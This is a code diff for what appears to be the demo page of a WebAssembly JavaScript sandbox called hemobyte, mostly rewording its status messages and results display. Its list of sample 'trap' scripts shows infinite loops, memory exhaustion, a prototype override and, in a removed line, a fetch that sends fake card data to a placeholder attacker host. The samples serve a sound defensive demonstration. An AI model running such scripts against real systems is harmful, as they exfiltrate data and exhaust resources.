@@ -94,8 +94,7 @@ const engine = new Promise((ready, fail) => {
         src.readOnly = true;
         $('reset').hidden = true;
         stat.className = 'stat';
-        stat.textContent =
-            'This browser blocks WebAssembly, so hemobyte can’t run here. Your browser is drawing these cells itself.';
+        stat.textContent = 'The WebAssembly engine couldn’t load. The browser is drawing the original cells instead.';
     };
     const load = async () => {
         if (own) {
@@ -153,7 +152,7 @@ const engine = new Promise((ready, fail) => {
         if (!broken && performance.now() - shown > 700) {
             shown = performance.now();
             stat.className = 'stat';
-            stat.textContent = `${(times.reduce((a, b) => a + b) / times.length).toFixed(1)} ms a frame, ${r.steps.toLocaleString('en')} steps, ${(w * h).toLocaleString('en')} pixels`;
+            stat.textContent = `${(times.reduce((a, b) => a + b) / times.length).toFixed(1)} ms per frame, ${r.steps.toLocaleString('en')} steps, ${(w * h).toLocaleString('en')} pixels`;
         }
     };
     let timer;
@@ -194,10 +193,10 @@ const engine = new Promise((ready, fail) => {
 {
     const TRAPS = [
         ['Loop forever', 'while (true) {}'],
-        ['Eat all the memory', 'const hoard = []\nfor (;;) hoard.push({ hoard })'],
-        ['Steal some data', 'const secrets = "card 4242"\nfetch("https://evil.example", { body: secrets })'],
+        ['Fill the heap', 'const hoard = []\nfor (;;) hoard.push({ hoard })'],
+        ['Make a network request', 'fetch("https://api.example/orders")'],
         ['Recurse forever', 'const down = n => down(n + 1) + 1\ndown(0)'],
-        ['Poison the next script', 'Array.prototype.map = () => "hacked"\n;[1, 2, 3].map(x => x * 2)'],
+        ['Override Array.prototype.map', 'Array.prototype.map = () => "hacked"\n;[1, 2, 3].map(x => x * 2)'],
     ];
     const box = $('traps'),
         bad = $('bad'),
@@ -228,24 +227,18 @@ const engine = new Promise((ready, fail) => {
             at = line ? ` Line ${line}.` : '';
         if (r.code && /^InternalError: interrupted/.test(v))
             return [
-                'Stopped.',
-                `It used up its 50 million steps in ${ms(r.ms)}. This page never froze.`,
+                'Step limit reached.',
+                `hemobyte stopped the script after 50 million steps (${ms(r.ms)}).`,
                 '',
                 1,
                 'loop',
             ];
         if (r.code && /^InternalError: out of memory/.test(v))
-            return [
-                'Stopped.',
-                `It hit the 64 MB limit after ${ms(r.ms)}. The rest of the page didn’t notice.`,
-                '',
-                1,
-                'memory',
-            ];
+            return ['Heap full.', `The script hit its 64 MB memory limit after ${ms(r.ms)}.`, '', 1, 'memory'];
         if (r.code && /^InternalError: stack overflow/.test(v))
             return [
-                'Stopped.',
-                `It called itself until the stack was full. hemobyte ended it in ${ms(r.ms)}, and nothing else fell over.`,
+                'Stack overflow.',
+                `The function called itself until it filled the stack (${ms(r.ms)}).`,
                 '',
                 1,
                 'stack',
@@ -255,8 +248,8 @@ const engine = new Promise((ready, fail) => {
             /'(fetch|XMLHttpRequest|WebSocket|require|process|document|window|localStorage)' is not defined/.test(v)
         )
             return [
-                'Nowhere to send it.',
-                `${v.match(/'(\w+)'/)[1]} doesn’t exist in here. A script gets network, files or a page only if you hand them over.`,
+                'No access.',
+                `This host doesn’t provide ${v.match(/'(\w+)'/)[1]}. Scripts can only use the tools you give them.`,
                 '',
                 1,
                 'steal',
@@ -264,9 +257,9 @@ const engine = new Promise((ready, fail) => {
         if (r.code) return ['Your script has a bug.', v.split('\n')[0] + '.' + at, r.out, 0, 'bug'];
         if (/prototype/.test(src) && r.next === '[ 2, 4, 6 ]')
             return [
-                'It only fooled itself.',
-                `map is broken in this engine, which is already gone. The next script got a clean one ${ms(r.nextMs)} later, and [1, 2, 3].map(x => x * 2) gave [2, 4, 6].`,
-                'This script got: ' + v,
+                'The next run starts clean.',
+                'The next script ran in a fresh VM. Its call to [1, 2, 3].map(x => x * 2) returned [2, 4, 6].',
+                'This script returned: ' + v,
                 1,
                 'poison',
             ];
@@ -341,10 +334,10 @@ const engine = new Promise((ready, fail) => {
     };
     engine.then(
         () => {
-            say('Your move.', 'Pick an attack, or write a worse one.');
+            say('Your move.', 'Choose an example or edit the script and press Run.');
         },
         () => {
-            say('Not in this browser.', 'It blocks WebAssembly, so hemobyte can’t run here.');
+            say('Demo unavailable.', 'The WebAssembly engine couldn’t load.');
             $('run').disabled = true;
             [...box.children].forEach((b) => (b.disabled = true));
         }
@@ -398,7 +391,7 @@ const engine = new Promise((ready, fail) => {
         const wins = order.filter((r) => ratio(r) > 1).length,
             mean = Math.exp(order.reduce((s, r) => s + Math.log(ratio(r)), 0) / n);
         $('speedTitle').textContent = `Faster on ${wins} of ${n} benchmarks`;
-        $('mean').textContent = `${mean.toFixed(3)}× the speed.`;
+        $('mean').textContent = `${mean.toFixed(3)}× speedup (geometric mean).`;
     };
     const show = (play) => {
         const r = RUNS.find((r) => r[0] === sel),
@@ -409,7 +402,7 @@ const engine = new Promise((ready, fail) => {
         draw();
         c.setAttribute('aria-valuenow', i + 1);
         c.setAttribute('aria-valuetext', `${r[0]}, ${v.toFixed(2)} times`);
-        pick.innerHTML = `<strong>${r[0]}</strong><span>${v.toFixed(2)}×</span><span class="muted">${r[1]}</span>`;
+        pick.innerHTML = `<strong>${r[0]}</strong> <span>${v.toFixed(2)}×</span> <span class="muted">${r[1]}</span>`;
         cancelAnimationFrame(raf);
         const t0 = performance.now(),
             lanes = [...race.children],
@@ -493,8 +486,8 @@ const engine = new Promise((ready, fail) => {
 {
     const LIST = [
             ['listInvoices', 'Reads invoices'],
-            ['getCustomer', 'Reads a customer'],
-            ['sendReminder', 'Sends an email'],
+            ['getCustomer', 'Looks up contact details'],
+            ['sendReminder', 'Simulates sending an email'],
         ],
         OFF = new Set(),
         src = $('task'),
@@ -559,7 +552,7 @@ const engine = new Promise((ready, fail) => {
         const n = last.calls.length,
             text = last.error ? (last.line ? `Line ${last.line}: ` : '') + last.error : last.answer;
         out = new TextEncoder().encode(text).length;
-        if (!last.error && n > 1) $('nCalls').textContent = n;
+        $('nCalls').textContent = `${n} tool ${n === 1 ? 'call' : 'calls'}`;
         let nice = text;
         if (!last.error)
             try {
@@ -572,7 +565,7 @@ const engine = new Promise((ready, fail) => {
             } catch {}
         const gone = (last.error?.match(/'(\w+)' is not defined/) || [])[1];
         ans.textContent = OFF.has(gone)
-            ? `Stopped at line ${last.line}. It has no ${gone}.`
+            ? `Line ${last.line}: ${gone} is disabled.`
             : nice.split('\n').slice(0, 12).join('\n');
     };
     const run = async () => {
@@ -612,7 +605,7 @@ const engine = new Promise((ready, fail) => {
                 { threshold: 0.2 }
             ).observe(document.querySelector('.duel')),
         () => {
-            ans.textContent = 'This browser blocks WebAssembly, so hemobyte can’t run here.';
+            ans.textContent = 'The WebAssembly engine couldn’t load.';
             $('runAgent').disabled = true;
             document.querySelectorAll('#tools input').forEach((i) => (i.disabled = true));
         }
@@ -670,13 +663,15 @@ SCN.live('ids', 9.5, 100, SCN.ids);
 // 7. The first-try suite: one cell per script, from a rerun judged by the suite's own rules.
 {
     const T = JSON.parse(samples.first),
-        E = ['hemobyte', 'QuickJS --experimental', 'QuickJS', 'QuickJS-NG'],
-        host = $('field');
+        host = $('field'),
+        results = $('case').querySelectorAll('td');
+    const labels = {
+        "ReferenceError: 'Intl' is not defined": 'Missing Intl',
+        'ReferenceError: Intl is not defined': 'Missing Intl',
+        'RangeError: Date value is NaN': 'Invalid date',
+        'RangeError: BigInt is too large to allocate': 'BigInt too large',
+    };
     let sel = 199;
-    host.innerHTML = E.map(
-        (n, i) =>
-            `<div class="crop"><p>${n}<b>${T.filter((t) => !(i in t[1])).length}</b></p><div><canvas${i ? ' aria-hidden="true"' : ' tabindex="0" role="slider" aria-label="Script" aria-valuemin="1" aria-valuemax="300"'}></canvas></div></div>`
-    ).join('');
     const cv = [...host.querySelectorAll('canvas')],
         px = cv.map((c) => new SCN.Pix(c));
     let cols = 75,
@@ -686,7 +681,7 @@ SCN.live('ids', 9.5, 100, SCN.ids);
     const draw = () => {
         const w = cv[0].parentElement.clientWidth;
         cols = w >= 420 ? 50 : 30;
-        const rows = 300 / cols;
+        const rows = T.length / cols;
         [S, U] = [7, 8]
             .map((s) => [s, Math.max(1, Math.floor((w / (cols * s)) * 2) / 2)])
             .sort((a, b) => b[0] * b[1] - a[0] * a[1])[0];
@@ -694,7 +689,6 @@ SCN.live('ids', 9.5, 100, SCN.ids);
             p.size(cols * S, rows * S);
             p.b.fill(C.k);
             cv[e].style.width = cols * S * U + 'px';
-            cv[e].style.height = rows * S * U + 'px';
             T.forEach((t, i) => {
                 const x = (i % cols) * S,
                     y = ((i / cols) | 0) * S,
@@ -719,26 +713,24 @@ SCN.live('ids', 9.5, 100, SCN.ids);
             });
             p.show();
         });
-        const [q, bad] = T[sel];
+        const [summary, bad, note] = T[sel];
+        const number = `Script ${sel + 1}`;
         cv[0].setAttribute('aria-valuenow', sel + 1);
-        cv[0].setAttribute('aria-valuetext', q);
-        const box = $('case');
-        box.replaceChildren();
-        const e = document.createElement('q');
-        e.textContent = q.length > 230 ? q.slice(0, 228).replace(/\s\S*$/, '') + ' …' : q;
-        box.append(e);
-        E.forEach((n, i) => {
-            const s = document.createElement('span');
-            s.className = i in bad ? 'no' : '';
-            s.textContent = `${n}: ${bad[i] ?? 'right'}`;
-            box.append(s);
+        cv[0].setAttribute('aria-valuetext', `${number}: ${summary}`);
+        $('scriptNumber').textContent = number + '\n';
+        $('request').textContent = summary + '\n';
+        $('difference').textContent = note ? note + '\n' : '';
+        results.forEach((cell, i) => {
+            cell.classList.toggle('hot', i in bad);
+            cell.textContent = ` ${labels[bad[i]] ?? bad[i] ?? 'Passed'}\n`;
+            cell.title = bad[i] ?? '';
         });
     };
     const at = (c, e) => {
         const r = c.getBoundingClientRect(),
             x = (((e.clientX - r.left) / r.width) * cols) | 0,
-            y = (((e.clientY - r.top) / r.height) * (300 / cols)) | 0;
-        return Math.max(0, Math.min(299, y * cols + Math.min(cols - 1, x)));
+            y = (((e.clientY - r.top) / r.height) * (T.length / cols)) | 0;
+        return Math.max(0, Math.min(T.length - 1, y * cols + Math.min(cols - 1, x)));
     };
     cv.forEach((c) => {
         const go = (e) => {
@@ -757,7 +749,7 @@ SCN.live('ids', 9.5, 100, SCN.ids);
         const d = { ArrowRight: 1, ArrowLeft: -1, ArrowDown: cols, ArrowUp: -cols }[e.key];
         if (d) {
             e.preventDefault();
-            sel = Math.max(0, Math.min(299, sel + d));
+            sel = Math.max(0, Math.min(T.length - 1, sel + d));
             draw();
         }
     };
